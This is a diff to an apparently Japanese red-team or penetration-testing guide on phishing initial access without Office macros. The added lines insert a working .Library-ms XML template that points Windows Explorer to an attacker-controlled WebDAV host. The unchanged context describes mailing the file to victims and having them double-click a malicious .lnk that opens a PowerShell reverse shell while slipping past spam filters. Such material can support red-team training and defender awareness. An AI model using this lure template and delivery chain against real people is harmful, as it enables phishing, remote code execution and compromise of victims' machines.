@@ -136,6 +136,27 @@ Officeマクロに対するセキュリティ製品の検知やGPO（グルー�
 
 1. **第1段階（`.Library-ms` の配送と開覧）**:
    WebDAV共有に接続するよう構成した `.Library-ms` ファイル（例: `config.Library-ms`）をメール等でターゲットに送付します。被害者がWindows Explorer上でこれをダブルクリックすると、リモート共有が通常のディレクトリのように開かれます。
+   ```xml
+  <?xml version="1.0" encoding="UTF-8"?>
+  <libraryDescription xmlns="http://schemas.microsoft.com/windows/2009/library">
+  <name>@windows.storage.dll,-34582</name>
+  <version>6</version>
+  <isLibraryPinned>true</isLibraryPinned>
+  <iconReference>imageres.dll,-1003</iconReference>
+  <templateInfo>
+  <folderType>{7d49d726-3c21-4f05-99aa-fdc2c9474656}</folderType>
+  </templateInfo>
+  <searchConnectorDescriptionList>
+  <searchConnectorDescription>
+  <isDefaultSaveLocation>true</isDefaultSaveLocation>
+  <isSupported>false</isSupported>
+  <simpleLocation>
+  <url>http://[Attacker.WebDAV.IP]</url>
+  </simpleLocation>
+  </searchConnectorDescription>
+  </searchConnectorDescriptionList>
+  </libraryDescription>
+   ```
 2. **第2段階（`.lnk` ショートカットの実行）**:
    WebDAV共有内に配置した悪意ある **`.lnk`** ショートカットファイル（例: `automatic_configuration.lnk`）を被害者にダブルクリックさせ、PowerShellリバースシェルを起動させます。直接Webリンクをメールで送る場合と異なり、`.lnk` のリンク先がスパムフィルターに事前解析されにくい利点があります。
 
